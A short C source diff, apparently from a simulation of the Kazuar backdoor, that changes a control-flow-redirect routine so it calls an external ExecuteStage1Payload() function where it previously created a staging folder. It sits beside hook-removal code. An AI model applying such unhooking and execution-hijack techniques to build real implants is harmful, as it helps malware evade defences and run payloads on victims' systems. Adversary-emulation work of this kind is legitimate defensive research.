@@ -156,15 +156,12 @@ BOOL UnhookAtAddress(LPCVOID lpSaved, LPVOID lpPatch, SIZE_T cbSize) {
     return (err == 0);
 }
 
+// Forward declaration — defined in dllmain.c
+extern void ExecuteStage1Payload(void);
+
 VOID MainRedirectTargetFunction() {
-    DebugLog("=== MainRedirectTargetFunction: Control flow redirected successfully ===");
-
-#ifdef ENABLE_COM_FOLDER
-    DebugLog("[*] Creating staging folder via COM Shell...");
-    CreateFolderViaCOM(L"C:\\", L"KazuarSimStaging");
-#endif
-
-    DebugLog("[*] Stage 1 complete — payload drop point ready");
+    DebugLog("=== Control flow redirected (Qtupnngh 2nd call) ===");
+    ExecuteStage1Payload();
 }
 
 #endif // ENABLE_CONTROL_FLOW_REDIRECT
